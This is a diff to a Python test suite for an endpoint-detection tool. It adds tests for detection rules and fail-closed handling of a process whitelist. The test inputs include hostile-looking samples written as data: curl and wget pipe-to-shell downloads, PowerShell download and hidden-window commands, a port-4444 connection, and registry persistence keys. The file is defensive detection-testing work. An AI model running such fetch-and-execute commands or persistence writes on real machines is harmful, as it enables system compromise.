@@ -4,6 +4,7 @@
 对应 docs/platforms/parity.md 中的「PowerShell 测试 → Python 测试」对照表。
 运行：python -m unittest discover -s tests -p "test_*.py"
 """
+import io
 import json
 import os
 import shutil
@@ -142,11 +143,12 @@ class TestRules(unittest.TestCase):
         return [a.rule for a in rules.evaluate(ev)]
 
     def test_r1_office_spawns_shell(self):
-        ev = _proc_ev('/usr/bin/bash', parent='C:\\Program Files\\Microsoft Office\\winword.exe')
+        ev = _proc_ev('C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',
+                      parent='C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE')
         self.assertIn('R1', self.rules_hit(ev))
 
     def test_r1_not_triggered_for_normal_parent(self):
-        ev = _proc_ev('/usr/bin/bash', parent='/usr/sbin/sshd')
+        ev = _proc_ev('C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', parent='C:\\Windows\\explorer.exe')
         self.assertNotIn('R1', self.rules_hit(ev))
 
     def test_r2_encoded_command(self):
@@ -206,10 +208,37 @@ class TestRules(unittest.TestCase):
     def test_evaluate_all_aggregates(self):
         evs = [
             _proc_ev('/bin/bash', cmd='curl http://x/y | sh'),
-            models.Event(event_type=models.EVENT_NETWORK_CONNECT, target={'port': 1337}),
+            models.Event(event_type=models.EVENT_NETWORK_CONNECT, target={'port': 4444}),
         ]
         self.assertEqual(len(rules.evaluate_all(evs)), 2)
 
+
+
+    def test_r3_curl_with_flags_before_url(self):
+        """双跑对比发现：原 R3 只匹配 "curl http"，会漏 "curl -s --max-time 1 http://…"。"""
+        ev = _proc_ev('/bin/bash', cmd='curl -s --connect-timeout 1 http://127.0.0.1/x.sh')
+        self.assertIn('R3', [a.rule for a in rules.evaluate(ev)])
+
+    def test_r3_wget_and_powershell_download(self):
+        for cmd in ('wget http://x/y.sh',
+                    'wget -q -O- http://x/y.sh',
+                    'Invoke-WebRequest http://x/y -OutFile y'):
+            ev = _proc_ev('/bin/bash', cmd=cmd)
+            self.assertIn('R3', [a.rule for a in rules.evaluate(ev)], cmd)
+
+    def test_r2_windowstyle_hidden(self):
+        ev = _proc_ev('/usr/bin/pwsh', cmd='pwsh -WindowStyle Hidden -File x.ps1')
+        self.assertIn('R2', [a.rule for a in rules.evaluate(ev)])
+
+    def test_r16_ifeo_debugger(self):
+        ev = models.Event(event_type=models.EVENT_REGISTRY_WRITE,
+                          target={'path': 'HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\\Debugger'})
+        self.assertIn('R16', [a.rule for a in rules.evaluate(ev)])
+
+    def test_r16_hku_user_run(self):
+        ev = models.Event(event_type=models.EVENT_REGISTRY_WRITE,
+                          target={'path': 'HKU\\S-1-5-21-1\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\X'})
+        self.assertIn('R16', [a.rule for a in rules.evaluate(ev)])
 
 # ---------------------------------------------------------------- receipts
 class TestReceipts(unittest.TestCase):
@@ -300,3 +329,65 @@ class TestStore(unittest.TestCase):
 
 if __name__ == '__main__':
     unittest.main(verbosity=2)
+
+
+# ---------------------------------------------------------------- fail-closed 回归
+class TestPolicyFailClosed(unittest.TestCase):
+    """第三方反馈 2026-11-07 的回归：白名单缺失/损坏时，系统关键进程必须仍是禁区。
+
+    旧实现把"缺失"与"损坏"都当成空白名单，导致 is_forbidden('lsass') 返回 False（fail-open）。
+    """
+
+    def setUp(self):
+        self.tmp = tempfile.mkdtemp(prefix='aegis-failclosed-')
+
+    def tearDown(self):
+        shutil.rmtree(self.tmp, ignore_errors=True)
+
+    def _write_bad(self):
+        p = os.path.join(self.tmp, 'bad.json')
+        with io.open(p, 'w', encoding='utf-8') as f:
+            f.write('{not json')
+        return p
+
+    def test_missing_tolerance_is_marked_missing(self):
+        tol = policy.load_tolerance(os.path.join(self.tmp, 'nope.json'))
+        self.assertEqual(tol.status, 'missing')
+        self.assertTrue(tol.degraded)
+
+    def test_corrupt_tolerance_is_marked_error(self):
+        tol = policy.load_tolerance(self._write_bad())
+        self.assertEqual(tol.status, 'error')
+        self.assertTrue(tol.degraded)
+        self.assertTrue(tol.error)
+
+    def test_forbidden_system_critical_even_without_tolerance(self):
+        for status_path in (os.path.join(self.tmp, 'nope.json'), self._write_bad()):
+            tol = policy.load_tolerance(status_path)
+            for name in ('lsass', 'csrss', 'winlogon', 'wininit', 'services', 'LSASS.EXE'):
+                self.assertTrue(policy.is_forbidden(tol, process_name=name),
+                                '缺失/损坏白名单时 %s 仍必须是禁区' % name)
+
+    def test_forbidden_by_path_without_tolerance(self):
+        tol = policy.load_tolerance(os.path.join(self.tmp, 'nope.json'))
+        self.assertTrue(policy.is_forbidden(tol, path='C:\\Windows\\System32\\lsass.exe'))
+        self.assertFalse(policy.is_forbidden(tol, path='C:\\Windows\\System32\\notepad.exe'))
+
+    def test_no_over_trust_when_degraded(self):
+        tol = policy.load_tolerance(os.path.join(self.tmp, 'nope.json'))
+        self.assertFalse(policy.is_tolerated(tol, process_name='explorer'))
+
+    def test_require_healthy_raises_when_degraded(self):
+        for p in (os.path.join(self.tmp, 'nope.json'), self._write_bad()):
+            tol = policy.load_tolerance(p)
+            with self.assertRaises(policy.PolicyDegradedError):
+                policy.require_healthy(tol)
+
+    def test_require_healthy_passes_for_real_tolerance(self):
+        real = os.path.join(ROOT, 'computer', 'immune-tolerance.json')
+        if not os.path.isfile(real):
+            self.skipTest('真实白名单不存在')
+        tol = policy.load_tolerance(real)
+        self.assertEqual(tol.status, 'ok')
+        self.assertFalse(tol.degraded)
+        policy.require_healthy(tol)  # 不抛异常即通过
